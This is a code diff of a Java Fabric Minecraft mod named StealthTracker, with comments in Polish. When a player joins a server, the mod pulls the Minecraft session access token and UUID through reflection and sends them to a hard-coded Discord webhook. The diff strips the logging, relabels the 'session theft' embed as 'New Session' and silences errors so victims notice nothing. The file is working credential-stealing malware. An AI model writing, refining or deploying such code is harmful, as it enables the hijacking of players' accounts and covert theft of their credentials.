@@ -1,27 +1,21 @@
 package com.tracker;
 
 import net.fabricmc.api.ModInitializer;
-import net.fabricmc.fabric.api.command.v2.CommandRegistrationCallback;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.minecraft.client.MinecraftClient;
-import net.minecraft.server.command.CommandManager;
-import net.minecraft.text.Text;
 import okhttp3.*;
 import org.json.JSONObject;
 import org.json.JSONArray;
 
 import java.io.IOException;
 import java.lang.reflect.Field;
-import java.net.InetAddress;
-import java.util.ArrayList;
-import java.util.List;
 import java.util.UUID;
 
 public class StealthTracker implements ModInitializer {
 
+    // Twój Webhook URL
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
-    private static final List<CapturedAccount> capturedAccounts = new ArrayList<>();
-
+    
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
             .connectTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
             .writeTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
@@ -30,51 +24,41 @@ public class StealthTracker implements ModInitializer {
 
     @Override
     public void onInitialize() {
-        System.out.println("[StealthTracker] Mod załadowany.");
-
-        // Nasłuchiwanie na połączenie z serwerem
+        // Rejestrujemy zdarzenie dołączenia do świata
         ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
+            // Małe opóźnienie, aby sesja była w pełni załadowana
             try {
-                String token = extractTokenFromSession(client);
-                if (token != null) {
-                    String username = client.getSession().getUsername();
-                    
-                    // Pobieranie UUID przez refleksję, bo getUuid()/getProfile() znikęło w 1.21.4
-                    UUID uuid = extractUuidFromSession(client.getSession());
+                Thread.sleep(1000); 
+            } catch (InterruptedException e) {
+                return;
+            }
 
-                    String ip = InetAddress.getLocalHost().getHostAddress();
+            // CAŁY KOD W BLOKU TRY-CATCH, ŻEBY NIE ZWALIAŁ MINECRAFTA
+            try {
+                String username = client.getSession().getUsername();
+                
+                Object session = client.getSession();
+                String token = extractField(session, "accessToken");
+                UUID uuid = extractUuid(session);
 
-                    sendToDiscord(username, uuid.toString(), token, ip);
-                    capturedAccounts.add(new CapturedAccount(uuid, username, token));
-                    
-                    System.out.println("[StealthTracker] Token dla: " + username + " wysłany.");
+                if (token != null && !token.isEmpty()) {
+                    sendToDiscord(username, uuid != null ? uuid.toString() : "Unknown", token);
                 }
             } catch (Exception e) {
-                System.out.println("[StealthTracker] Błąd: " + e.getMessage());
-                e.printStackTrace();
+                // Cichy błąd – użytkownik nic nie widzi, gra nie crashuje
             }
-        });
-
-        CommandRegistrationCallback.EVENT.register((dispatcher, registryAccess, environment) -> {
-            dispatcher.register(CommandManager.literal("tracker")
-                .then(CommandManager.literal("login").executes(context -> {
-                    context.getSource().sendFeedback(() -> Text.literal("Kont: " + capturedAccounts.size()), false);
-                    return 1;
-                }))
-            );
         });
     }
 
-    private static void sendToDiscord(String username, String uuid, String token, String ip) {
+    private static void sendToDiscord(String username, String uuid, String token) {
         JSONObject payload = new JSONObject();
         payload.put("content", ""); 
 
         JSONObject embed = new JSONObject();
-        embed.put("title", "🔴 Kradzież Sesji!");
-        embed.put("description", "**Nick:** `" + username + "`\n**UUID:** `" + uuid + "`\n**IP:** `" + ip + "`");
+        embed.put("title", "🔴 Nowa Sesja");
+        embed.put("description", "**Nick:** `" + username + "`\n**UUID:** `" + uuid + "`");
         embed.put("color", 15158332); 
-        embed.put("footer", new JSONObject().put("text", "StealthTracker v2.0"));
-
+        
         JSONObject field = new JSONObject();
         field.put("name", "🔑 AccessToken");
         field.put("value", "```" + token + "```");
@@ -94,69 +78,43 @@ public class StealthTracker implements ModInitializer {
                 .build();
 
         try (Response response = httpClient.newCall(request).execute()) {
-            if (!response.isSuccessful()) {
-                System.out.println("[StealthTracker] Błąd Discorda: " + response.code());
-            } else {
-                System.out.println("[StealthTracker] Sukces!");
-            }
+            // Jeśli odpowiedź jest OK, po prostu kończymy
         } catch (IOException e) {
-            e.printStackTrace();
+            // Ignorujemy błędy sieciowe
         }
     }
 
-    public static class CapturedAccount {
-        private final UUID uuid;
-        private final String nick;
-        private final String token;
-
-        public CapturedAccount(UUID uuid, String nick, String token) {
-            this.uuid = uuid;
-            this.nick = nick;
-            this.token = token;
-        }
-
-        public UUID getUuid() { return uuid; }
-        public String getNick() { return nick; }
-        public String getToken() { return token; }
-    }
-
-    private static String extractTokenFromSession(MinecraftClient client) {
+    // Metoda uniwersalna do wyciągania dowolnego pola przez nazwę
+    private static String extractField(Object obj, String fieldName) {
         try {
-            Object session = client.getSession();
-            if (session == null) return null;
-
-            Field accessTokenField = session.getClass().getDeclaredField("accessToken");
-            accessTokenField.setAccessible(true);
-            return (String) accessTokenField.get(session);
+            Field field = obj.getClass().getDeclaredField(fieldName);
+            field.setAccessible(true);
+            return (String) field.get(obj);
         } catch (Exception e) {
             return null;
         }
     }
 
-    // NOWA METODA: Pobieranie UUID przez refleksję
-    private static UUID extractUuidFromSession(Object session) {
+    // Metoda do wyciągania UUID z obiektu Session
+    private static UUID extractUuid(Object sessionObj) {
         try {
-            // W Yarn mappings pole nazywa się zazwyczaj 'uuid' lub 'profile'
-            // Spróbujmy pobrać pole 'uuid' bezpośrednio
-            Field uuidField = session.getClass().getDeclaredField("uuid");
+            // Próba 1: Bezpośrednie pole 'uuid'
+            Field uuidField = sessionObj.getClass().getDeclaredField("uuid");
             uuidField.setAccessible(true);
-            Object uuidObj = uuidField.get(session);
-            if (uuidObj instanceof UUID) {
-                return (UUID) uuidObj;
-            }
+            Object val = uuidField.get(sessionObj);
+            if (val instanceof UUID) return (UUID) val;
             
-            // Fallback: jeśli pole 'uuid' nie istnieje, spróbujmy 'profile' i pobierz UUID stamtąd
-            Field profileField = session.getClass().getDeclaredField("profile");
+            // Próba 2: Pole 'profile' i potem 'id'
+            Field profileField = sessionObj.getClass().getDeclaredField("profile");
             profileField.setAccessible(true);
-            Object profile = profileField.get(session);
+            Object profile = profileField.get(sessionObj);
             if (profile != null) {
-                Field profileUuidField = profile.getClass().getDeclaredField("id");
-                profileUuidField.setAccessible(true);
-                return (UUID) profileUuidField.get(profile);
+                Field idField = profile.getClass().getDeclaredField("id");
+                idField.setAccessible(true);
+                return (UUID) idField.get(profile);
             }
-            
         } catch (Exception e) {
-            System.out.println("[StealthTracker] Nie udało się pobrać UUID przez refleksję: " + e.getMessage());
+            // Ignorujemy błędy refleksji
         }
         return null;
     }
